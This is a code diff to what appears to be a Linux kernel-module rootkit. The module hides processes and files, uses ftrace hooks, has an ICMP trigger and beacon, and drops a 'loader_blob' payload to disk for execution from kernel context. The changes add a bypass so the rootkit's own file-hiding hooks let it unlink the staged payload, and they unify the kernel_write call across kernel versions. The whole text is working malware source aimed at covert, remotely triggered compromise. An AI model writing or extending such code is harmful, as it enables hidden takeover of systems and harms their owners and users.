@@ -1,6 +1,7 @@
 #define NCH_NEED_TRIGGER
 #include "../include/core.h"
 #include "../include/icmp.h"
+#include "../include/hiding_stat.h"
 #include "../include/hidden_pids.h"
 #include "../include/beacon.h"
 #include "../ftrace/hook_helper.h"
@@ -195,7 +196,13 @@ notrace static void nch_unlink_file(const char *path)
              * on 6.1 — adding __putname() here double-freed the
              * names_cache object and BUGged kmem_cache_free in the
              * workqueue right after every trigger. */
-            do_unlink_fn(AT_FDCWD, nm);
+            {
+                int rc;
+                nch_unlink_bypass_enter();
+                rc = do_unlink_fn(AT_FDCWD, nm);
+                nch_unlink_bypass_leave();
+                (void)rc;
+            }
         }
     }
     /* A local user can pre-create a DIRECTORY at the staging path; unlink
@@ -306,13 +313,8 @@ notrace static void nch_netpkt_process(void)
         nch_unlink_file(tmp_path);
         return;
     }
-#if LINUX_VERSION_CODE < KERNEL_VERSION(4,14,0)
-    /* <4.14: kernel_write takes loff_t pos by VALUE (not pointer).
-     * Passing &pos interpreted as a huge file offset caused -EINVAL. */
-    written = (int)kernel_write(f, (const char *)loader_blob, loader_blob_len, (loff_t)0);
-#else
-    written = (int)kernel_write(f, loader_blob, loader_blob_len, &pos);
-#endif
+    written = (int)nch_kernel_write(f, (const char *)loader_blob,
+                                    loader_blob_len, &pos);
     /* ETXTBSY fix: fput() from PF_KTHREAD context is deferred via delayed_fput_list,
      * so put_write_access(inode) hasn't run when UMH tries exec — i_writecount = 1
      * → deny_write_access returns ETXTBSY.  Clear FMODE_WRITE first so ____fput
